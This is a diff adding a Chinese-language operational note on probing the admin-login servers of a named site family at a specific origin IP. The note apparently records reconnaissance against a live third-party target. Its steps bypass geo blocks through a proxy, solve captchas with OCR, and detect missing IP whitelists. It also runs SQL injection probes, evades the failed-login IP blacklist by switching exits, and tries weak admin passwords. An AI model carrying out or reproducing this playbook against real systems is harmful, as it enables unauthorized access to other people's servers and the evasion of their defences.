@@ -1,0 +1,36 @@
+# 场景
+mm555.co 白标盘同族「管理员登录」vhost 集群中，部分线路 admin 登录无来源 IP 白名单（任意 IP 可尝试口令），部分有。本条给出判型方法 + 登录接口注入面收口结论。
+
+# 前置
+- 能过源站 geo 的出口（本例 CliProxy TW 网关，US 出口 403/11566B geo 页）。
+- curl --resolve <vhost>:443:216.250.97.6 强制直连源站（部分线路 DNS 在 CF，仍以源站 vhost 路由为准）。
+- 验证码 OCR（tesseract 或 ddddocr）；登录页 textarea#pubkey 内嵌 RSA 公钥。
+
+# 判型步骤
+1) vhost 探活：GET / 每条线路 → 200/8364B、title=管理员登录（同模板同 MD5）。
+2) 取验证码：GET /Free/VCode?_=0.123（cookie jar 存会话）→ 200 image/jpeg 90x38，OCR 得 4 位码。
+3) 登录 POST 判 IP 层（必须先用有效验证码，否则先被 State:5 拦）：
+   POST /Member/AjaxLogin?_=0.4
+   X-Requested-With: XMLHttpRequest
+   Content-Type: application/x-www-form-urlencoded
+   account=admin&password=<RSA_PKCS1_v1_5("wrongpass")>&code=<OCR码>&mfacode=
+   - {"State":-1,"Msg":"登入的IP无效!"} → 该线有 IP 白名单（对照线）。
+   - {"State":-1,"Msg":"用户名或密码不正确!"}（200/49B）→ 无 IP 白名单，直接进密码校验。
+   校验顺序实测为：验证码 → IP → 口令。
+
+# 注入面判型（无白名单线路上，各单发一次）
+- error-based：account=admin' / admin" → 无 SQL 报错。
+- boolean：admin' AND '1'='1 vs '1'='2 → 响应同文同字节。
+- time-based：admin'; WAITFOR DELAY '0:0:3'-- → 无时延差异。
+- 注释绕过：admin'-- → 仍「用户名或密码不正确」。
+- 空密码：password= 空 → {"State":-1,"Msg":"请输入登陆密码!"}（服务端强制非空）。
+全部阴性 → 登录接口按参数化处理，注入/绕过路线收口。
+
+# 风控注意
+- 部分线路（如 wuh5）维护登录失败 IP 黑名单：同出口失败约 3-4 次即 403/10990B「ERROR 403 访问地区受限…多次登录失败」，换出口/减速。
+
+# 失败常见原因
+- 用错/错验证码：先回 State:5「请输入正确的验证码!」，被误判为白名单。
+- 走 CDN 解析而非 --resolve 源站：行为可能不一致。
+- 触发 IP 黑名单后 403，误判为 geo 封。
+- 弱凭据单试（admin/a12345678 等）未命中 ≠ 判据失效；本条仅证明来源限制缺失，凭据面另判。
